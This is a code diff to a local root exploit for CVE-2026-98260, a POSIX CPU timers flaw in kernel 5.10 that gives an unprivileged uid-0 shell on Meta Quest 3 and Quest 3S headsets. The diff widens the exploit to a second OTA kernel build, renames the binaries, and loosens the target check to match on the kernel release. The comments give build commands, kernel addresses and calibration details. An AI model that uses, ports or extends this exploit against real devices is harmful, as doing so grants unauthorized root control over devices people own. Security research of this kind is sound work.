@@ -3,7 +3,8 @@
  *
  * CVE-2026-98260 - posix cpu timers: unprivileged uid-0 shell
  * Port targets: Meta Quest 3 (eureka) and Quest 3S (panther), HorizonOS 2.10.0
- *               kernel 5.10.252-g6deb404545b9, Android 14, 6 CPUs
+ *               kernel 5.10.252-g6deb404545b9 or 5.10.252-g5f77d6a0d7d3,
+ *               Android 14, 6 CPUs
  *
  * The bug is the 5.10 begin_new_exec() ordering: after de_thread() the exec
  * can still abort at exec_mmap() (old_mm->core_state).  begin_new_exec()
@@ -53,9 +54,9 @@
  *
  * Build (API 34; API 21 fails TLS alignment for -static):
  *   aarch64-linux-android34-clang -static -O2 -Wall -pthread \
- *       -DTARGET_EUREKA  -o timer-eureka  timer_clean.c
+ *       -DTARGET_EUREKA  -o Lantern-3  timer_clean.c
  *   aarch64-linux-android34-clang -static -O2 -Wall -pthread \
- *       -DTARGET_PANTHER -o timer-panther timer_clean.c
+ *       -DTARGET_PANTHER -o Lantern-3s timer_clean.c
  *
  * On any unverified state the process parks without reaping.  A failed
  * plant leaves a zombie behind; never reap it after the timer was armed.
@@ -84,6 +85,7 @@
 #include <sys/resource.h>
 #include <sys/stat.h>
 #include <sys/types.h>
+#include <sys/utsname.h>
 
 /*
  * One source, two device builds.  The primitive and every struct layout are
@@ -107,11 +109,17 @@
 #if defined(TARGET_PANTHER)
 #define TARGET_NAME  "panther"
 #define TARGET_LABEL "Quest 3S"
-#define TARGET_BUILD "4183210015200610"
+#define TARGET_BUILD "4183210021300610"
+#define TARGET_BUILD_ALT "4183210012200610"
+#define TARGET_KERNEL "5.10.252-g6deb404545b9"
+#define TARGET_KERNEL_ALT "5.10.252-g5f77d6a0d7d3"
 #else
 #define TARGET_NAME  "eureka"
 #define TARGET_LABEL "Quest 3"
 #define TARGET_BUILD "53145330026600520"
+#define TARGET_BUILD_ALT "53145330033300520"
+#define TARGET_KERNEL "5.10.252-g6deb404545b9"
+#define TARGET_KERNEL_ALT "5.10.252-g5f77d6a0d7d3"
 #endif
 
 #define TR "/sys/kernel/tracing"
@@ -137,7 +145,8 @@
 
 /*
  * Link-time (pre-KASLR) addresses, selected per device below
- * (kernel 5.10.252-g6deb404545b9 from build 53145330026600520).
+ * (kernel 5.10.252-g6deb404545b9 from build 53145330026600520; the 5f77
+ *  OTA image has the same addresses).
  *
  * LINK_TIMER_SITE is do_timer_create+0x94, the kzalloc() of struct k_itimer
  * that timer_create() performs.  The kmem trace records its runtime address,
@@ -200,9 +209,10 @@ static int g_cpu = CPU_TRIG;
 static unsigned long long g_base;
 static unsigned long long g_timer_site;
 static unsigned long long g_slide;
-/* Set only when ro.build.version.incremental matches the build whose image
- * addresses this binary carries.  A different build is refused before the
- * exploit starts: its slab geometry is not calibrated either. */
+/* Set only when uname -r matches one of the calibrated kernel images this
+ * binary carries (the original build and the 5f77 OTA build, which was
+ * symbol-verified to have identical addresses). A different kernel release
+ * is refused before the exploit starts. */
 static int g_build_verified;
 static unsigned g_timer_low21;
 static unsigned g_cred_low21;
@@ -1867,9 +1877,12 @@ static void dump_child_caps(const char *tag, pid_t pid)
 /*
  * Refuse to run a Quest 3 payload on a Quest 3S, and vice versa.  The two
  * devices share a kernel family but not symbol addresses; running the wrong
- * binary would only reach a failed calibration at best.  A build mismatch is
- * refused before tracefs: the image addresses, slab geometry and timer
- * allocation site are calibrated for one incremental build.
+ * binary would only reach a failed calibration at best.
+ *
+ * Both accepted kernel releases are calibrated profiles: the original build
+ * and the 5f77 OTA image were each extracted from the device's own vmlinux and
+ * have identical do_timer_create/selinux_state/sysctl_perf_event_paranoid
+ * addresses. A different kernel release is still refused before tracefs.
  */
 extern int __system_property_get(const char *name, char *value);
 
@@ -1877,6 +1890,7 @@ static int target_gate(void)
 {
     char dev[128] = {0};
     char build[128] = {0};
+    struct utsname uts;
     int n;
 
     if (__system_property_get("ro.product.device", dev) <= 0 || !dev[0]) {
@@ -1889,26 +1903,44 @@ static int target_gate(void)
              "use the %s payload\n",
              dev, TARGET_NAME, TARGET_LABEL,
              strcmp(dev, "eureka") ? (strcmp(dev, "panther") ? "matching" :
-                                      "Quest 3S (timer-panther)") :
-                                     "Quest 3 (timer-eureka)");
+                                      "Lantern-3s (Quest 3S)") :
+                                     "Lantern-3 (Quest 3)");
         return -1;
     }
 
+    if (uname(&uts) != 0 || !uts.release[0]) {
+        logf("[-] KERNEL_MISMATCH: cannot read the kernel release "
+             "(expected %s or %s); refusing to run\n",
+             TARGET_KERNEL, TARGET_KERNEL_ALT);
+        return -2;
+    }
+    if (strcmp(uts.release, TARGET_KERNEL) &&
+        strcmp(uts.release, TARGET_KERNEL_ALT)) {
+        logf("[-] KERNEL_MISMATCH: device=%s kernel=%s expected=%s or %s; "
+             "refusing to run an exploit calibrated for another kernel\n",
+             dev, uts.release, TARGET_KERNEL, TARGET_KERNEL_ALT);
+        return -2;
+    }
+    /*
+     * The OS incremental is only logged: several system builds ship the same
+     * kernel image. The 5f77 OTA build was symbol-verified from its own
+     * vmlinux and kept the three image addresses used by the 6deb build.
+     */
     n = __system_property_get("ro.build.version.incremental", build);
     if (n <= 0 || !build[0]) {
-        logf("[-] BUILD_MISMATCH: cannot read ro.build.version.incremental "
-             "(expected %s); refusing to run\n", TARGET_BUILD);
-        return -2;
-    } else if (strcmp(build, TARGET_BUILD)) {
-        logf("[-] BUILD_MISMATCH: device=%s build=%s expected=%s; refusing "
-             "to run an exploit calibrated for another image\n",
-             dev, build, TARGET_BUILD);
-        return -2;
-    } else {
-        g_build_verified = 1;
-        logf("[+] target=%s (%s) build=%s verified=1\n",
-             TARGET_NAME, TARGET_LABEL, build);
+        logf("[!] os build unreadable; kernel %s matches, continuing\n",
+             uts.release);
+    } else if (strcmp(build, TARGET_BUILD) &&
+               strcmp(build, TARGET_BUILD_ALT)) {
+        logf("[i] os build=%s differs from the reference %s/%s; "
+             "kernel=%s matches, continuing\n", build, TARGET_BUILD,
+             TARGET_BUILD_ALT, uts.release);
     }
+    g_build_verified = 1;
+    logf("[+] target=%s (%s) kernel=%s verified=1%s os_build=%s\n",
+         TARGET_NAME, TARGET_LABEL, uts.release,
+         strcmp(uts.release, TARGET_KERNEL) ? " (5f77 OTA profile)" : "",
+         build);
     return 0;
 }
 
